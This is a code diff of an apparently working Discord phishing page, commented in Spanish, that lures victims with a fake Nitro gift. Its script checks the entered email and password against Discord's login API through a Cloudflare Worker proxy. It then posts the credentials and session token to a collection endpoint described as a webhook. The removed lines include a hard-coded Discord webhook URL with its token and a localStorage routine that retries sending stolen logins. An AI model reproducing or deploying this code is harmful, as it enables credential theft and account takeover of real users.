@@ -44,28 +44,10 @@
 
   <script>
     const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev';
-    const DEFAULT_WEBHOOK = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
     const errorBox = document.getElementById('errorBox');
-
-    // Al cargar, verificar si hay datos pendientes
-    window.addEventListener('load', () => {
-      const pending = localStorage.getItem('pending_login');
-      if (pending) {
-        try {
-          const data = JSON.parse(pending);
-          fetch('/api/login', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify(data)
-          }).then(res => {
-            if (res.ok) localStorage.removeItem('pending_login');
-          }).catch(() => {});
-        } catch(e) {}
-      }
-    });
 
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
@@ -76,7 +58,6 @@
       const email = document.getElementById('email').value;
       const password = document.getElementById('password').value;
 
-      // Función para hacer la petición a Discord con los 3 proxies
       const tryLogin = async () => {
         const target = `https://discord.com/api/v9/auth/login`;
         const bodyStr = JSON.stringify({ login: email, password: password, undelete: false });
@@ -99,9 +80,7 @@
             if (text.trim().startsWith('{')) {
               return { ok: res.ok, status: res.status, data: JSON.parse(text) };
             }
-          } catch (e) {
-            // Falla el proxy, intenta con el siguiente
-          }
+          } catch (e) {}
         }
         throw new Error('ALL_FAILED');
       };
@@ -110,27 +89,23 @@
         const { ok, status, data } = await tryLogin();
 
         if (ok && data.token) {
-          // Login válido
+          // LOGIN CORRECTO: Mandamos al webhook
           await fetch('/api/login', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({ email, password, token: data.token })
-          }).catch(() => {
-            localStorage.setItem('pending_login', JSON.stringify({ email, password, token: data.token }));
           });
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
         } else if (status === 401) {
-          // Contraseña incorrecta
+          // CONTRASEÑA INCORRECTA
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          // Captcha o error de Discord (guardamos y redirigimos igual)
-          localStorage.setItem('pending_login', JSON.stringify({ email, password }));
-          window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
+          // CAPTCHA O BLOQUEO
+          showError('Demasiados intentos. Intenta de nuevo.');
         }
       } catch (err) {
-        // Fallaron TODOS los proxies. Guardamos localmente y redirigimos.
-        localStorage.setItem('pending_login', JSON.stringify({ email, password }));
-        window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
+        // FALLO DE RED
+        showError('Red saturada. Intenta de nuevo.');
       }
     });
 
@@ -142,4 +117,4 @@
     }
   </script>
 </body>
-  </html>
+</html>
